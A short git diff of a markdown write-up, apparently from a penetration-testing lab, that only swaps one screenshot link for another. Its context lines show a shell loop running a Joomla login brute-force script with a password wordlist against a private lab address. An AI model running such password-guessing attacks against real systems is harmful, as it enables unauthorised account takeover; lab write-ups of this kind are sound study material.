@@ -96,7 +96,7 @@ The formatting is a bit different when stringing oneliners together due to the n
 
 `while read i; do echo -e "Testing "${i};python3 joomla-brute.py -u http://172.16.10.100 -w mega_wordlists.txt -usr ${i};done<users.txt`
 
-![image](https://user-images.githubusercontent.com/94591811/172029097-c572c01d-3244-4925-9eb5-a2a3976f5f06.png)
+![image](https://user-images.githubusercontent.com/94591811/172035748-85a737cf-9eff-4890-b6ad-a487b400f738.png)
 
 Huzzah! 
 
